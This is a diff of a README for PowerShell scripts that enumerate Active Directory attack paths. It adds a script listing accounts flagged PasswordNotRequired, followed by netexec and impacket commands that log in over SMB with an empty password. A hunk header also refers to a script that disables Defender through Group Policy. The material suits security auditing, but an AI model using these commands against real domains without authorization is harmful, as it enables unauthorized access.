@@ -1,6 +1,7 @@
 # Active Directory PowerShell Scripts  
 
->PowerShell Scripts to aid in Active directory enumeration and identifying high value objects or permissions:  
+>Objective: Identify Active Directory Attack paths.  
+>PowerShell Scripts to aid in Active directory enumeration and identifying high value objects or permissions.  
   
 1. Potential weak accounts target by malicious actors with weak passwords
 2. Notable AD User Accounts that have not change their passwords and did not logon since given date. - Dormant  
@@ -13,6 +14,7 @@
 9. LAPS Discovery
 10. Workstation Resourcs
 11. Abuse Group Policy Edit Permission on GPO.  
+12. Password Not Required for login  
 
 ----  
 
@@ -25,6 +27,7 @@
 >Thanks too all for your support by buying me ***coffee***, thanks you so much `\o/`  
   
 ----  
+
 ## Potential Weak Targets  
 
 >PowerShell active directory script to Identify accounts targeted by malicious actors that gain internal network access:
@@ -438,3 +441,40 @@ Run the following scritp to set the GPO setting and disable Defender antivirus: 
 
 ----  
 
+## Password Not Required  
+
+>PowerShell script to get Active Directory user enabled accounts in the domain that have the flag `PasswordNotRequired`  
+
+```PowerShell
+Import-Module ActiveDirectory
+
+# Target domain
+$Domain = "domain.local.lab"
+
+Write-Host "Checking domain $Domain for enabled accounts with 'PasswordNotRequired' flag set..." -ForegroundColor Cyan
+
+# Query AD users
+$Users = Get-ADUser -Filter * -Server $Domain -Properties PasswordNotRequired, Enabled, SamAccountName, DisplayName | 
+         Where-Object { $_.Enabled -eq $true -and $_.PasswordNotRequired -eq $true }
+
+if ($Users) {
+    Write-Host "`n[!] Found accounts with 'PasswordNotRequired' enabled:`n" -ForegroundColor Red
+    $Users | Select-Object SamAccountName, DisplayName, Enabled, PasswordNotRequired | Format-Table -AutoSize
+
+    # Optional: Export results
+    $OutFile = ".\WeakAccounts_PasswordNotRequired.csv"
+    $Users | Select-Object SamAccountName, DisplayName, Enabled, PasswordNotRequired |
+             Export-Csv -Path $OutFile -NoTypeInformation
+    Write-Host "`nResults exported to $OutFile" -ForegroundColor Yellow
+}
+else {
+    Write-Host "`n[+] No enabled accounts found with 'PasswordNotRequired' set." -ForegroundColor Green
+}
+```  
+
+>Abuse of these accounts with no password required is only possible if Domain Password policy is set to Minimum password length: 0    
+
+```
+netexec smb domain.local.lab -u WinstonV -p '' --pass-pol
+impacket-smbclient WinstonV@domain.local.lab -no-pass
+```
